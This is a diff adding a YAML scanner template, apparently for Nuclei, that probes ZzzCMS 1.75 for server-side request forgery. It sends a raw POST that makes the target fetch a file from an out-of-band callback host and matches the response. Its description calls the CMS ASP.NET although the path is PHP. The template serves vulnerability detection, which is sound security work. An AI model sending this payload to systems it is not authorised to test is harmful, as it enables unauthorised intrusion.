@@ -1,0 +1,43 @@
+id: zzzcms-ssrf
+name: ZzzCMS 1.75 - Server-Side Request Forgery
+author: ritikchaddha
+severity: high
+description: ZzzCMS (A Lightweight ASP.NET content management system) is vulnerable to SSRF(Server-Side Request Forgery).
+tags:
+- zzzcms
+- ssrf
+- oast
+- vuln
+- nuclei
+references:
+- https://www.hacking8.com/bug-web/Zzzcms/Zzzcms-1.75-ssrf.html
+info:
+  cwe-id: CWE-918
+  imported-from: nuclei
+variables:
+  filename: iltr
+requests:
+- raw:
+  - 'POST /plugins/ueditor/php/controller.php?action=catchimage&upfolder=1 HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    source[0]=http://{{interactsh-url}}/iltr.txt'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: interactsh_protocol
+    words:
+    - http
+  - type: word
+    condition: and
+    words:
+    - '{"state":'
+    - 'list":'
+  - type: status
+    status:
+    - 200
